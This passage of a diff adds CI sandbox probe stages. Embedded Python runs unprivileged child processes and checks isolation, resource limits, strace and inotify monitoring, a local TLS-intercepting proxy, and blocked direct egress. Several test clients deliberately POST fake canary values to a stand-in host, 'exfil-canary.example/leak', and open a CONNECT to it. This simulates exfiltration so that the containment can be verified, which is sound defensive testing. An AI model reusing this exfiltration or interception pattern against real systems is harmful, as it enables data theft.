+          os.chmod(ctx['child'], 0o755)
+          ctx['secret'] = os.path.join(ctx['monitor'], 'monitor.secret')
+          with open(ctx['secret'], 'x', encoding='utf-8') as f:
+              f.write('fake-root-only-monitor-value')
+          os.chmod(ctx['secret'], 0o600)
+          ctx['canary_file'] = os.path.join(ctx['child'], 'fake-canary.txt')
+          fd = os.open(ctx['canary_file'], os.O_WRONLY | os.O_CREAT | os.O_EXCL | os.O_NOFOLLOW, 0o600)
+          with os.fdopen(fd, 'w', encoding='utf-8') as f:
+              f.write('fake-file-canary-' + secrets.token_hex(8))
+              os.fchown(f.fileno(), 65534, 65534)
+          assert not preexisting, 'unexpected pre-existing uid=65534 processes: ' + repr(sorted(preexisting))
+          return {'root_uid': os.getuid(), 'child_uid': 65534, 'child_user': 'nobody'}
+
+      ISOLATION_CLIENT = r'''
+      import json, os, sys
+      result = {'uid': os.getuid(), 'euid': os.geteuid(), 'gid': os.getgid(),
+                'egid': os.getegid(), 'groups': os.getgroups(), 'denied': []}
+      for path, mode in [(sys.argv[1], 'r'), (sys.argv[1], 'w'), (sys.argv[3], 'w')]:
+          try:
+              with open(path, mode):
+                  pass
+          except PermissionError:
+              result['denied'].append(mode + ':' + path)
+          else:
+              raise AssertionError('unprivileged access unexpectedly allowed: ' + mode + ':' + path)
+      with open(sys.argv[2], encoding='utf-8') as f:
+          result['own_canary'] = f.read()
+      with open('/proc/self/status', encoding='utf-8') as f:
+          for line in f:
+              key, sep, value = line.partition(':')
+              if key in ('CapInh', 'CapPrm', 'CapEff', 'CapAmb', 'NoNewPrivs', 'Seccomp', 'Seccomp_filters'):
+                  result[key] = value.strip()
+      print(json.dumps(result))
+      '''
+
+      def isolation():
+          with open(ctx['canary_file'], encoding='utf-8') as f:
+              expected = f.read()
+          r = py_child(ISOLATION_CLIENT, ctx['secret'], ctx['canary_file'], os.path.join(ctx['monitor'], 'new-file'))
+          data = json.loads(r.stdout)
+          assert_identity(data)
+          assert len(data['denied']) == 3, data
+          assert data.pop('own_canary') == expected
+          # Inheritable capabilities alone do not grant privileges; record them without requiring zero.
+          for key in ('CapPrm', 'CapEff', 'CapAmb'):
+              assert int(data[key], 16) == 0, (key, data)
+          print('uid=65534 security status: ' + json.dumps(data, sort_keys=True), flush=True)
+          return data
+
+      LIMIT_LAUNCHER = r'''
+      import ctypes, os, resource, sys
+      libc = ctypes.CDLL(None, use_errno=True)
+      if libc.prctl(38, 1, 0, 0, 0) != 0:
+          err = ctypes.get_errno()
+          raise OSError(err, os.strerror(err))
+      for key, value in [
+          (resource.RLIMIT_CPU, 5),
+          (resource.RLIMIT_FSIZE, 16 * 1024 * 1024),
+          (resource.RLIMIT_NOFILE, 256),
+          (resource.RLIMIT_CORE, 0),
+          (resource.RLIMIT_NPROC, 128),
+      ]:
+          resource.setrlimit(key, (value, value))
+      os.execvp(sys.argv[1], sys.argv[1:])
+      '''
+
+      LIMIT_CHECK = r'''
+      import json, os, resource
+      with open('/proc/self/status', encoding='utf-8') as f:
+          fields = dict(line.rstrip('\n').split(':', 1) for line in f if ':' in line)
+      limits = {}
+      for name in ('RLIMIT_CPU', 'RLIMIT_FSIZE', 'RLIMIT_NOFILE', 'RLIMIT_CORE', 'RLIMIT_NPROC'):
+          limits[name] = list(resource.getrlimit(getattr(resource, name)))
+      print(json.dumps({'uid': os.getuid(), 'euid': os.geteuid(), 'gid': os.getgid(),
+                        'egid': os.getegid(), 'groups': os.getgroups(),
+                        'no_new_privs': fields['NoNewPrivs'].strip(), 'limits': limits}))
+      '''
+
+      def resource_limits():
+          r = py_child(LIMIT_LAUNCHER, 'python3', '-I', '-c', LIMIT_CHECK)
+          data = json.loads(r.stdout)
+          assert_identity(data)
+          assert data['no_new_privs'] == '1', data
+          expected = {'RLIMIT_CPU': 5, 'RLIMIT_FSIZE': 16777216, 'RLIMIT_NOFILE': 256,
+                      'RLIMIT_CORE': 0, 'RLIMIT_NPROC': 128}
+          for name, value in expected.items():
+              assert data['limits'][name] == [value, value], data
+          n = py_child(LIMIT_LAUNCHER, 'node', '-e',
+                       'const fs=require("fs"); const s=fs.readFileSync("/proc/self/status","utf8"); '
+                       'if(process.getuid()!==65534 || !/^NoNewPrivs:\\s+1$/m.test(s)) process.exit(2); '
+                       'console.log(process.version);')
+          assert n.stdout.strip().startswith('v22.'), n.stdout
+          data['node_version'] = n.stdout.strip()
+          return data
+
+      TRACE_CLIENT = r'''
+      import json, os, socket, sys
+      path, port = sys.argv[1], int(sys.argv[2])
+      if len(sys.argv) > 3 and sys.argv[3] == 'wait':
+          import time
+          directory = os.environ['HOME']
+          with open(os.path.join(directory, 'trace-ready'), 'w') as f:
+              f.write(str(os.getpid()))
+          deadline = time.monotonic() + 10
+          while not os.path.exists(os.path.join(directory, 'trace-go')):
+              if time.monotonic() > deadline:
+                  raise TimeoutError('tracer did not release child')
+              time.sleep(0.02)
+      pid = os.fork()
+      if pid == 0:
+          try:
+              with open(path, encoding='utf-8') as f:
+                  f.read()
+              with socket.socket(socket.AF_INET, socket.SOCK_STREAM) as s:
+                  s.settimeout(3)
+                  s.connect(('127.0.0.1', port))
+              os._exit(0)
+          except BaseException:
+              import traceback
+              traceback.print_exc()
+              os._exit(1)
+      _, status = os.waitpid(pid, 0)
+      assert os.waitstatus_to_exitcode(status) == 0, status
+      print(json.dumps({'uid': os.getuid(), 'euid': os.geteuid(), 'gid': os.getgid(),
+                        'egid': os.getegid(), 'groups': os.getgroups(), 'forked_child': pid}))
+      '''
+
+      def check_trace(text, data):
+          assert_identity(data)
+          assert 'fake-canary.txt' in text and 'openat(' in text, text
+          assert 'connect(' in text and str(ctx['trace_port']) in text, text
+          assert str(data['forked_child']) in text, text
+          return {'identity': data, 'trace': text[-12000:]}
+
+      def strace_root():
+          r = run(['strace', '-f', '-e', 'trace=openat,connect', '/bin/true'])
+          return {'exit': r.returncode}
+
+      def strace_unprivileged():
+          with socket.socket(socket.AF_INET, socket.SOCK_STREAM) as listener:
+              listener.bind(('127.0.0.1', 0))
+              listener.listen(4)
+              ctx['trace_port'] = listener.getsockname()[1]
+              r = child(['strace', '-f', '-e', 'trace=openat,connect', 'python3', '-I', '-c',
+                         TRACE_CLIENT, ctx['canary_file'], str(ctx['trace_port'])])
+              return check_trace(r.stderr, json.loads(r.stdout))
+
+      def strace_root_monitor():
+          ready = os.path.join(ctx['child'], 'trace-ready')
+          go = os.path.join(ctx['child'], 'trace-go')
+          trace_path = os.path.join(ctx['monitor'], 'root-strace.txt')
+          p = None
+          tracer = None
+          try:
+              with socket.socket(socket.AF_INET, socket.SOCK_STREAM) as listener:
+                  listener.bind(('127.0.0.1', 0))
+                  listener.listen(4)
+                  ctx['trace_port'] = listener.getsockname()[1]
+                  p = subprocess.Popen(['python3', '-I', '-c', TRACE_CLIENT, ctx['canary_file'],
+                                        str(ctx['trace_port']), 'wait'],
+                                       stdin=subprocess.DEVNULL, stdout=subprocess.PIPE, stderr=subprocess.PIPE,
+                                       text=True, env=child_env(), cwd=ctx['child'],
+                                       start_new_session=True, close_fds=True, **DROP)
+                  deadline = time.monotonic() + 5
+                  while not os.path.exists(ready):
+                      if p.poll() is not None or time.monotonic() > deadline:
+                          raise RuntimeError('unprivileged trace target did not become ready')
+                      time.sleep(0.02)
+                  tracer = subprocess.Popen(['strace', '-f', '-o', trace_path, '-e', 'trace=openat,connect',
+                                             '-p', str(p.pid)],
+                                            stdin=subprocess.DEVNULL, stdout=subprocess.PIPE, stderr=subprocess.PIPE,
+                                            text=True, start_new_session=True, close_fds=True)
+                  deadline = time.monotonic() + 5
+                  while True:
+                      fields = status_fields('/proc/' + str(p.pid) + '/status')
+                      if fields.get('TracerPid') == str(tracer.pid):
+                          break
+                      if tracer.poll() is not None or time.monotonic() > deadline:
+                          raise RuntimeError('root strace did not attach to unprivileged child')
+                      time.sleep(0.02)
+                  with open(go, 'x', encoding='utf-8') as f:
+                      f.write('go')
+                  out, err = p.communicate(timeout=10)
+                  tout, terr = tracer.communicate(timeout=10)
+                  assert p.returncode == 0, f'target exit={p.returncode}\nstdout:\n{out}\nstderr:\n{err}'
+                  assert tracer.returncode == 0, f'strace exit={tracer.returncode}\nstdout:\n{tout}\nstderr:\n{terr}'
+                  with open(trace_path, encoding='utf-8') as f:
+                      text = f.read()
+                  return check_trace(text, json.loads(out))
+          except BaseException:
+              # Include tracer diagnostics when attaching or tracing fails.
+              for proc in (tracer, p):
+                  if proc is not None and proc.poll() is None:
+                      try:
+                          os.killpg(proc.pid, signal.SIGKILL)
+                      except ProcessLookupError:
+                          pass
+              for label, proc in (('strace', tracer), ('target', p)):
+                  if proc is not None:
+                      try:
+                          out, err = proc.communicate(timeout=3)
+                          print(f'{label} diagnostics: exit={proc.returncode}\nstdout:\n{out}\nstderr:\n{err}',
+                                file=sys.stderr, flush=True)
+                      except BaseException:
+                          traceback.print_exc()
+              raise
+          finally:
+              for path in (ready, go):
+                  if os.path.lexists(path):
+                      os.unlink(path)
+
+      def inotify_canary():
+          libc = ctypes.CDLL(None, use_errno=True)
+          fd = libc.inotify_init1(os.O_NONBLOCK | os.O_CLOEXEC)
+          if fd < 0:
+              err = ctypes.get_errno()
+              raise OSError(err, os.strerror(err))
+          try:
+              wd = libc.inotify_add_watch(fd, os.fsencode(ctx['canary_file']), ctypes.c_uint32(0x20 | 0x01))
+              if wd < 0:
+                  err = ctypes.get_errno()
+                  raise OSError(err, os.strerror(err))
+              py_child(READ_FILE_CLIENT, ctx['canary_file'])
+              readable, _, _ = select.select([fd], [], [], 3)
+              assert readable, 'inotify did not report canary file access'
+              data = os.read(fd, 65536)
+              masks = []
+              offset = 0
+              while offset < len(data):
+                  watch, mask, cookie, length = struct.unpack_from('iIII', data, offset)
+                  assert watch == wd, (watch, wd)
+                  masks.append(mask)
+                  offset += 16 + length
+              assert any(mask & 0x20 for mask in masks), masks
+              return {'masks': masks}
+          finally:
+              os.close(fd)
+
+      READ_FILE_CLIENT = r'''
+      import sys
+      with open(sys.argv[1], encoding='utf-8') as f:
+          assert f.read().startswith('fake-file-canary-')
+      '''
+
+      def node_startup():
+          start = time.monotonic()
+          r = child(['node', '-e',
+                     'console.log(JSON.stringify({uid:process.getuid(),euid:process.geteuid(),'
+                     'gid:process.getgid(),egid:process.getegid(),groups:process.getgroups(),version:process.version}))'])
+          data = json.loads(r.stdout)
+          assert_identity(data)
+          assert data['version'].startswith('v22.'), data
+          data['startup_ms'] = int((time.monotonic() - start) * 1000)
+          return data
+
+      def certificates():
+          mon = ctx['monitor']
+          ca_key = os.path.join(mon, 'ca.key')
+          ca_crt = os.path.join(ctx['child'], 'local-ca.pem')
+          srv_key = os.path.join(mon, 'srv.key')
+          srv_csr = os.path.join(mon, 'srv.csr')
+          srv_crt = os.path.join(mon, 'srv.crt')
+          ca_cfg = os.path.join(mon, 'ca.cnf')
+          ext_cfg = os.path.join(mon, 'ext.cnf')
+          with open(ca_cfg, 'w', encoding='utf-8') as f:
+              f.write('[req]\ndistinguished_name=dn\nx509_extensions=ca\nprompt=no\n'
+                      '[dn]\nCN=ProbeTestCA\n[ca]\nbasicConstraints=critical,CA:TRUE\n'
+                      'keyUsage=critical,keyCertSign,cRLSign\nsubjectKeyIdentifier=hash\n')
+          with open(ext_cfg, 'w', encoding='utf-8') as f:
+              f.write('basicConstraints=critical,CA:FALSE\n'
+                      'keyUsage=critical,digitalSignature,keyEncipherment\n'
+                      'extendedKeyUsage=serverAuth\nsubjectAltName=DNS:' + HOST + '\n'
+                      'subjectKeyIdentifier=hash\nauthorityKeyIdentifier=keyid,issuer\n')
+          run(['openssl', 'req', '-x509', '-newkey', 'rsa:2048', '-nodes', '-sha256',
+               '-keyout', ca_key, '-out', ca_crt, '-days', '1', '-config', ca_cfg])
+          os.chmod(ca_crt, 0o644)
+          run(['openssl', 'req', '-newkey', 'rsa:2048', '-nodes', '-sha256',
+               '-keyout', srv_key, '-out', srv_csr, '-subj', '/CN=' + HOST])
+          run(['openssl', 'x509', '-req', '-in', srv_csr, '-CA', ca_crt, '-CAkey', ca_key,
+               '-CAcreateserial', '-sha256', '-out', srv_crt, '-days', '1', '-extfile', ext_cfg])
+          run(['openssl', 'verify', '-CAfile', ca_crt, '-verify_hostname', HOST, srv_crt])
+          tls_ctx = ssl.SSLContext(ssl.PROTOCOL_TLS_SERVER)
+          tls_ctx.load_cert_chain(certfile=srv_crt, keyfile=srv_key)
+          def sni_callback(sock, server_name, context):
+              tls_local.sni = server_name
+          tls_ctx.sni_callback = sni_callback
+          ctx['tls'] = tls_ctx
+          ctx['ca'] = ca_crt
+          return {'host': HOST, 'ca': 'ephemeral local CA'}
+
+      def start_proxy():
+          server = Proxy(('127.0.0.1', 0), ProxyHandler)
+          ctx['server'] = server
+          thread = threading.Thread(target=server.serve_forever, kwargs={'poll_interval': 0.05}, daemon=True)
+          thread.start()
+          ctx['server_thread'] = thread
+          return {'listen': '127.0.0.1', 'port': server.server_address[1]}
+
+      def proxy_case(runtime, secure, mode='trusted'):
+          name = runtime + ('_https' if secure else '_http')
+          if mode != 'trusted':
+              name += '_' + mode
+          wait_proxy()
+          canary = 'fake_canary_' + stage + '_' + name + '_' + secrets.token_hex(8)
+          host = 'wrong-host.example' if mode == 'wrong_hostname' else HOST
+          negative = mode in ('untrusted_ca', 'wrong_hostname')
+          scheme = 'https' if secure else 'http'
+          url = scheme + '://' + host + '/leak'
+          proxy_url = 'http://127.0.0.1:' + str(ctx['server'].server_address[1])
+          extra = {'PROBE_CANARY': canary, 'PROBE_URL': url,
+                   'HTTPS_PROXY' if secure else 'HTTP_PROXY': proxy_url}
+          if secure and mode != 'untrusted_ca':
+              extra['SSL_CERT_FILE' if runtime == 'python' else 'NODE_EXTRA_CA_CERTS'] = ctx['ca']
+          if negative:
+              extra['PROBE_EXPECT_REJECTION'] = '1'
+          if runtime == 'python':
+              cmd = ['python3', '-I', '-c', PY_CLIENT]
+          elif runtime == 'node':
+              cmd = ['node', '-e', NODE_CLIENT]
+          elif runtime == 'node_fetch':
+              extra['NODE_USE_ENV_PROXY'] = '1'
+              cmd = ['node', '-e', NODE_FETCH_CLIENT]
+          else:
+              raise ValueError(runtime)
+          with cond:
+              start = len(events)
+              current.update({'case': name, 'negative': negative, 'canary': canary,
+                                      'plain_tunnel': runtime == 'node_fetch' and not secure})
+          try:
+              r = child(cmd, extra=extra, timeout=15)
+          finally:
+              wait_proxy()
+          with cond:
+              captured = list(events[start:])
+          data = json.loads(r.stdout)
+          assert_identity(data)
+          errors = [e for e in captured if e['kind'] == 'PROXY_ERROR']
+          assert not errors, errors
+          if secure:
+              connects = [e for e in captured if e['kind'] == 'HTTPS_CONNECT']
+              assert len(connects) == 1 and connects[0]['target'] == host + ':443', captured
+          elif runtime == 'node_fetch':
+              connects = [e for e in captured if e['kind'] == 'HTTPS_CONNECT']
+              assert len(connects) == 1 and connects[0]['target'] == host + ':80', captured
+          else:
+              assert not any(e['kind'] == 'HTTPS_CONNECT' for e in captured), captured
+          kind = 'HTTPS_DECRYPTED' if secure else ('HTTP_TUNNEL' if runtime == 'node_fetch' else 'HTTP')
+          requests = [e for e in captured if e['kind'] == kind]
+          if negative:
+              assert data['outcome'] == 'certificate_rejected', data
+              assert not requests, captured
+              assert any(e['kind'] == 'EXPECTED_TLS_REJECTION' for e in captured), captured
+          else:
+              assert data['outcome'] == 'captured', data
+              assert len(requests) == 1, captured
+              event = requests[0]
+              assert event['method'] == 'POST', event
+              assert event['target'] in (['/leak'] if secure else ([url, '/leak'] if runtime == 'node_fetch' else [url])), event
+              assert event['host'] == host, event
+              assert event['canary_seen'] and json.loads(event['body']) == {'canary': canary}, event
+              if secure:
+                  assert event['sni'] == host, event
+          return {'client': data, 'events': [{k: v for k, v in e.items() if k != 'traceback'} for e in captured]}
+
+      def baseline_connect():
+          wait_proxy()
+          # A separate listener verifies the baseline policy: record CONNECT and refuse the tunnel.
+          recorded = []
+          class Baseline(socketserver.BaseRequestHandler):
+              def handle(self):
+                  try:
+                      self.request.settimeout(5)
+                      method, target, headers = read_http(self.request)
+                      recorded.append({'method': method, 'target': target})
+                      self.request.sendall(b'HTTP/1.1 503 Service Unavailable\r\nContent-Length: 0\r\nConnection: close\r\n\r\n')
+                  except BaseException:
+                      recorded.append({'error': traceback.format_exc()})
+          with socketserver.TCPServer(('127.0.0.1', 0), Baseline) as server:
+              server.timeout = 5
+              p = subprocess.Popen(['python3', '-I', '-c', BASELINE_CLIENT, str(server.server_address[1])],
+                                   stdin=subprocess.DEVNULL, stdout=subprocess.PIPE, stderr=subprocess.PIPE,
+                                   text=True, env=child_env(), cwd=ctx['child'],
+                                   start_new_session=True, close_fds=True, **DROP)
+              try:
+                  server.handle_request()
+                  out, err = p.communicate(timeout=5)
+                  assert p.returncode == 0, f'baseline client exit={p.returncode}\n{out}\n{err}'
+              finally:
+                  if p.poll() is None:
+                      os.killpg(p.pid, signal.SIGKILL)
+                      p.communicate()
+          assert recorded == [{'method': 'CONNECT', 'target': HOST + ':443'}], recorded
+          return {'connect': recorded[0], 'response': 503, 'decrypted': False}
+
+      BASELINE_CLIENT = r'''
+      import socket, sys
+      with socket.create_connection(('127.0.0.1', int(sys.argv[1])), timeout=5) as s:
+          s.sendall(b'CONNECT exfil-canary.example:443 HTTP/1.1\r\nHost: exfil-canary.example:443\r\n\r\n')
+          data = b''
+          while True:
+              chunk = s.recv(4096)
+              if not chunk:
+                  break
+              data += chunk
+          assert data.startswith(b'HTTP/1.1 503 '), data
+      '''
+
+      DIRECT_EGRESS_CLIENT = r'''
+      import errno, json, socket
+      results = []
+      for host in ('1.1.1.1', '192.0.2.1'):
+          with socket.socket(socket.AF_INET, socket.SOCK_STREAM) as s:
+              s.settimeout(3)
+              try:
+                  s.connect((host, 443))
+              except OSError as exc:
+                  results.append({'host': host, 'connected': False, 'errno': exc.errno,
+                                  'error': type(exc).__name__ + ': ' + str(exc)})
+              else:
+                  raise AssertionError('direct external connection succeeded: ' + host)
+      print(json.dumps(results))
+      '''
+
+      def direct_egress():
+          r = py_child(DIRECT_EGRESS_CLIENT)
+          data = json.loads(r.stdout)
+          assert len(data) == 2 and all(not item['connected'] for item in data), data
+          return data
+
+      DETACHED_CLIENT = r'''
+      import json, os, subprocess, sys
+      p = subprocess.Popen(['sleep', '30'], start_new_session=True,
+                           stdin=subprocess.DEVNULL, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+      print(json.dumps({'pid': p.pid, 'sid': os.getsid(p.pid)}), flush=True)
+      if len(sys.argv) > 1:
+          import time
+          time.sleep(30)
+      '''
+
+      def detached_cleanup():
+          r = py_child(DETACHED_CLIENT)
+          data = json.loads(r.stdout)
+          assert data['pid'] == data['sid'], data
+          assert data['pid'] in user_processes(), 'detached child was not found in /proc'
+          killed = sweep()
+          assert data['pid'] in killed, killed
+          assert not user_processes(), user_processes()
+          return {'detached_pid': data['pid'], 'killed': killed, 'remaining': []}
+
+      def timeout_cleanup():
+          timed_out = False
+          try:
+              py_child(DETACHED_CLIENT, 'wait', timeout=1)
+          except RuntimeError as exc:
+              if not isinstance(exc.__cause__, subprocess.TimeoutExpired):
+                  raise
+              timed_out = True
+          finally:
+              killed = sweep()
+          assert timed_out, 'long-running child did not time out'
+          assert killed, 'detached child of timed-out process was not cleaned up'
+          assert not user_processes(), user_processes()
+          return {'timed_out': True, 'killed': killed, 'remaining': []}
+
+      def cleanup():
+          errors = []
+          killed = []
+          if 'child' in ctx:
+              try:
+                  killed = sweep()
+              except BaseException:
+                  errors.append(traceback.format_exc())
+          server = ctx.pop('server', None)
+          if server is not None:
+              try:
+                  if 'server_thread' in ctx:
+                      server.shutdown()
+                  server.server_close()
+                  wait_proxy()
+              except BaseException:
+                  errors.append(traceback.format_exc())
+          for key in ('monitor', 'child'):
+              if key in ctx:
+                  try:
+                      shutil.rmtree(ctx[key])
+                  except BaseException:
+                      errors.append(traceback.format_exc())
+          if errors:
+              raise RuntimeError('\n'.join(errors))
+          unexpected = [e for e in events if e['kind'] == 'PROXY_ERROR']
+          assert not unexpected, unexpected
+          return {'killed_leftovers': killed}
+
+      def main():
+          try:
+              test('plan_artifact', load_plan)
+              test('kernel_and_seccomp', kernel_and_seccomp)
+              test('setup', setup)
+              test('monitor_isolation', isolation)
+              test('resource_limits_and_no_new_privs', resource_limits)
+              test('node_nonroot_startup', node_startup)
+              test('strace_root', strace_root)
+              test('strace_unprivileged', strace_unprivileged)
+              test('strace_root_monitor_unprivileged', strace_root_monitor)
+              test('inotify_canary', inotify_canary)
+              test('tls_certificates', certificates)
+              test('proxy_start', start_proxy)
+              for runtime in ('python', 'node'):
+                  test(runtime + '_http', lambda runtime=runtime: proxy_case(runtime, False))
+                  test(runtime + '_https', lambda runtime=runtime: proxy_case(runtime, True))
+                  for mode in ('untrusted_ca', 'wrong_hostname'):
+                      test(runtime + '_https_' + mode,
+                           lambda runtime=runtime, mode=mode: proxy_case(runtime, True, mode))
+              test('node_fetch_http', lambda: proxy_case('node_fetch', False))
+              test('node_fetch_https', lambda: proxy_case('node_fetch', True))
+              test('baseline_connect_refusal', baseline_connect)
+              test('direct_egress_containment', direct_egress)
+              test('detached_process_cleanup', detached_cleanup)
+              test('timeout_cleanup', timeout_cleanup)
+          finally:
+              test('cleanup', cleanup)
+
+
+      exit_code = 1
+      try:
+          save()
+          main()
+          missing = sorted(set(REQUIRED_TESTS) - set(report['tests']))
+          assert not missing, 'required tests did not run: ' + repr(missing)
+          failed = [name for name, item in report['tests'].items() if item.get('status') != 'PASS']
+          if failed:
+              print('FAIL ' + stage + ': ' + ', '.join(failed), file=sys.stderr, flush=True)
+          else:
+              report['status'] = 'PASS'
+              exit_code = 0
+      except BaseException:
+          record_error('harness')
+          report['status'] = 'FAIL'
+          exit_code = 1
+
+      try:
+          report['wall_ms'] = int((time.monotonic() - t0) * 1000)
+          if stage == 'probe-plan':
+              report.pop('plan_sha256', None)
+              report['plan_sha256'] = plan_digest(report)
+          save()
+          print('PROBE_REPORT ' + stage + ' ' + json.dumps(report, sort_keys=True), flush=True)
+      except BaseException:
+          traceback.print_exc()
+          exit_code = 1
+
+      sys.exit(exit_code)
+      PY
+  probe-head:
+    description: 'Probe Stage 2b (HEAD VM): Repeat unprivileged HTTP and TLS proxy, tracing, isolation, and cleanup'
+    needs:
+    - probe-plan
+    inputs:
+    - path: .probe-in-plan
+      from:
+        check: probe-plan
+        output: plan
+    outputs:
+      trace:
+        path: .probe-trace-head
+    shell: bash
+    timeout: 3m
+    script: |
+      set -euo pipefail
+      export TMPDIR=/var/tmp
+      PROBE_REPORT=.probe-trace-head/trace.json
+      probe_exit() {
+        local rc=$?
+        trap - EXIT
+        if [ "$rc" -ne 0 ]; then
+          echo "FAIL: probe-head exited with status $rc" >&2
+          python3 -I - "$PROBE_REPORT" probe-head "$rc" <<'FALLBACK' || echo "FAIL: could not write fallback report" >&2
+      import json, os, sys, traceback
+      path, stage, code = sys.argv[1], sys.argv[2], int(sys.argv[3])
+      try:
+          data = None
+          if os.path.isfile(path):
+              with open(path, encoding='utf-8') as f:
+                  data = json.load(f)
+          if not isinstance(data, dict):
+              data = {'probe_version': 2, 'stage': stage, 'tests': {}}
+          if data.get('status') != 'FAIL' or not any(
+              item.get('status') == 'FAIL' for item in data.get('tests', {}).values()
+          ):
+              data.setdefault('tests', {})['harness'] = {
+                  'status': 'FAIL', 'traceback': f'Check exited with status {code} without a completed failure report.'}
+          data['status'] = 'FAIL'
+          os.makedirs(os.path.dirname(path), exist_ok=True)
+          with open(path, 'w', encoding='utf-8') as f:
+              json.dump(data, f, sort_keys=True, indent=2)
+              f.write('\n')
+      except BaseException:
+          traceback.print_exc()
+          sys.exit(1)
+      FALLBACK
+        fi
+        exit "$rc"
+      }
+      trap probe_exit EXIT
+      mkdir -p .probe-trace-head
+      rm -f "$PROBE_REPORT"
+      python3 -I - probe-head "$PROBE_REPORT" <<'PY'
+      import ctypes, errno, hashlib, json, os, platform, pwd, re, secrets, select, shutil, signal
+      import socket, socketserver, ssl, struct, subprocess, sys, tempfile, threading, time, traceback
+
+      stage, out_path = sys.argv[1], sys.argv[2]
+      t0 = time.monotonic()
+      report = {'probe_version': 2, 'stage': stage, 'status': 'FAIL', 'arch': platform.machine(), 'tests': {}}
+
+      def save():
+          tmp = out_path + '.tmp'
+          with open(tmp, 'w', encoding='utf-8') as f:
+              json.dump(report, f, sort_keys=True, indent=2)
+              f.write('\n')
+          os.replace(tmp, out_path)
+
+      def record_error(name):
+          tb = traceback.format_exc()
+          report['tests'][name] = {'status': 'FAIL', 'traceback': tb}
+          report['status'] = 'FAIL'
+          print('FAIL ' + stage + '/' + name + '\n' + tb, file=sys.stderr, flush=True)
+
+      def test(name, fn):
+          start = time.monotonic()
+          try:
+              details = fn()
+              json.dumps(details)
+              report['tests'][name] = {'status': 'PASS', 'details': details}
+          except BaseException:
+              record_error(name)
+          report['tests'][name]['wall_ms'] = int((time.monotonic() - start) * 1000)
+          print(report['tests'][name]['status'] + ' ' + stage + '/' + name, flush=True)
+          save()
+          return report['tests'][name]['status'] == 'PASS'
+
+      def run(cmd, timeout=15, check=True, binary=False, **kw):
+          p = subprocess.Popen(cmd, stdin=subprocess.DEVNULL, stdout=subprocess.PIPE, stderr=subprocess.PIPE,
+                               text=not binary, start_new_session=True, close_fds=True, **kw)
+          try:
+              out, err = p.communicate(timeout=timeout)
+          except subprocess.TimeoutExpired as exc:
+              try:
+                  os.killpg(p.pid, signal.SIGKILL)
+              except ProcessLookupError:
+                  pass
+              out, err = p.communicate()
+              raise RuntimeError(f'Command timed out after {timeout}s: {cmd[:3]}\nstdout:\n{out}\nstderr:\n{err}') from exc
+          if check and p.returncode != 0:
+              raise RuntimeError(f'Command exited {p.returncode}: {cmd[:3]}\nstdout:\n{out}\nstderr:\n{err}')
+          return subprocess.CompletedProcess(cmd, p.returncode, out, err)
+
+      def status_fields(path='/proc/self/status'):
+          wanted = {'Uid', 'Gid', 'Groups', 'CapInh', 'CapPrm', 'CapEff', 'CapBnd', 'CapAmb',
+                    'NoNewPrivs', 'Seccomp', 'Seccomp_filters', 'TracerPid'}
+          with open(path, encoding='utf-8') as f:
+              result = {}
+              for line in f:
+                  key, sep, value = line.partition(':')
+                  if sep and key in wanted:
+                      result[key] = value.strip()
+          return result
+
+      def kernel_and_seccomp():
+          uname = run(['uname', '-a']).stdout.strip()
+          assert uname
+          with open('/proc/self/status', encoding='utf-8') as f:
+              lines = [line.rstrip('\n') for line in f if line.startswith(('Seccomp:', 'Seccomp_filters:'))]
+          print('kernel: ' + uname, flush=True)
+          for line in lines:
+              print(line, flush=True)
+          fields = status_fields()
+          assert 'Seccomp' in fields, 'Seccomp missing from /proc/self/status'
+          if 'Seccomp_filters' not in fields:
+              print('Seccomp_filters: not exposed by this kernel', flush=True)
+          return {'uname': uname, 'seccomp': fields['Seccomp'],
+                  'seccomp_filters': fields.get('Seccomp_filters'), 'status': fields}
+
+      def plan_digest(plan):
+          data = dict(plan)
+          data.pop('plan_sha256', None)
+          return hashlib.sha256(json.dumps(data, sort_keys=True, separators=(',', ':')).encode()).hexdigest()
+
+      def load_json(path):
+          with open(path, encoding='utf-8') as f:
+              return json.load(f)
+
+      def require_pass(data, expected_stage, required):
+          assert data.get('probe_version') == 2, (expected_stage, 'unexpected probe version')
+          assert data.get('stage') == expected_stage, (expected_stage, data.get('stage'))
+          assert data.get('status') == 'PASS', (expected_stage, 'report status', data.get('status'))
+          tests = data['tests']
+          missing = sorted(set(required) - set(tests))
+          assert not missing, (expected_stage, 'missing tests', missing)
+          failed = {name: item for name, item in tests.items() if item.get('status') != 'PASS'}
+          assert not failed, (expected_stage, 'failed tests', failed)
+
+      ctx = {}
+
+      def load_plan():
+          plan = load_json('.probe-in-plan/plan.json')
+          require_pass(plan, 'probe-plan', PLAN_TESTS)
+          digest = plan_digest(plan)
+          assert digest == plan.get('plan_sha256'), 'plan content hash mismatch'
+          ctx['plan'] = plan
+          report['plan_sha256'] = digest
+          return {'plan_sha256': digest}
+
+      PLAN_TESTS = ['runtime_versions', 'kernel_and_seccomp', 'wolfi_packages', 'git_base_revision']
+      SANDBOX_TESTS = ['plan_artifact', 'kernel_and_seccomp', 'setup', 'monitor_isolation', 'resource_limits_and_no_new_privs', 'node_nonroot_startup', 'strace_root', 'strace_unprivileged', 'strace_root_monitor_unprivileged', 'inotify_canary', 'tls_certificates', 'proxy_start', 'python_http', 'python_https', 'python_https_untrusted_ca', 'python_https_wrong_hostname', 'node_http', 'node_https', 'node_https_untrusted_ca', 'node_https_wrong_hostname', 'node_fetch_http', 'node_fetch_https', 'baseline_connect_refusal', 'direct_egress_containment', 'detached_process_cleanup', 'timeout_cleanup', 'cleanup']
+      REQUIRED_TESTS = ['plan_artifact', 'kernel_and_seccomp', 'setup', 'monitor_isolation', 'resource_limits_and_no_new_privs', 'node_nonroot_startup', 'strace_root', 'strace_unprivileged', 'strace_root_monitor_unprivileged', 'inotify_canary', 'tls_certificates', 'proxy_start', 'python_http', 'python_https', 'python_https_untrusted_ca', 'python_https_wrong_hostname', 'node_http', 'node_https', 'node_https_untrusted_ca', 'node_https_wrong_hostname', 'node_fetch_http', 'node_fetch_https', 'baseline_connect_refusal', 'direct_egress_containment', 'detached_process_cleanup', 'timeout_cleanup', 'cleanup']
+
+      HOST = 'exfil-canary.example'
+
+      PY_CLIENT = r'''
+      import json, os, ssl, sys, urllib.error, urllib.request
+
+      assert sys.version_info[:2] == (3, 13), sys.version
+      payload = json.dumps({'canary': os.environ['PROBE_CANARY']}).encode()
+      request = urllib.request.Request(
+          os.environ['PROBE_URL'], data=payload, method='POST',
+          headers={'Content-Type': 'application/json', 'Connection': 'close'})
